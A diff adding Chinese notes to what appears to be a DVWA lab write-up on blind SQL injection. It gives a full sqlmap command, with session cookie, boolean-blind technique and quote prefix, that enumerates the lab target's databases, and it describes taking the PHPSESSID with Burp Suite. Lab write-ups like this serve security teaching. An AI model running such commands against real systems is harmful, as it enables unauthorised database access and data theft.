@@ -1,0 +1,5 @@
+纯手工注入显然过于麻烦
+我们可以利用强大的开源工具sqlmap进行自动化的爆破
+python sqlmap.py -u "http://172.17.0.13:13410/vulnerabilities/sqli_blind/?id=1&Submit=Submit#" --cookie="security=low; PHPSESSID=ldbfnudfopfremu76bb8di9l13" --technique=B --prefix="'" --batch --dbs
+
+首先，我们使用burpsuite拦截请求，然后获取HTTP头中cookie字段里的PHPSESSID信息，technique指定盲注类型，闭合方式选择' 先选择爆破数据库
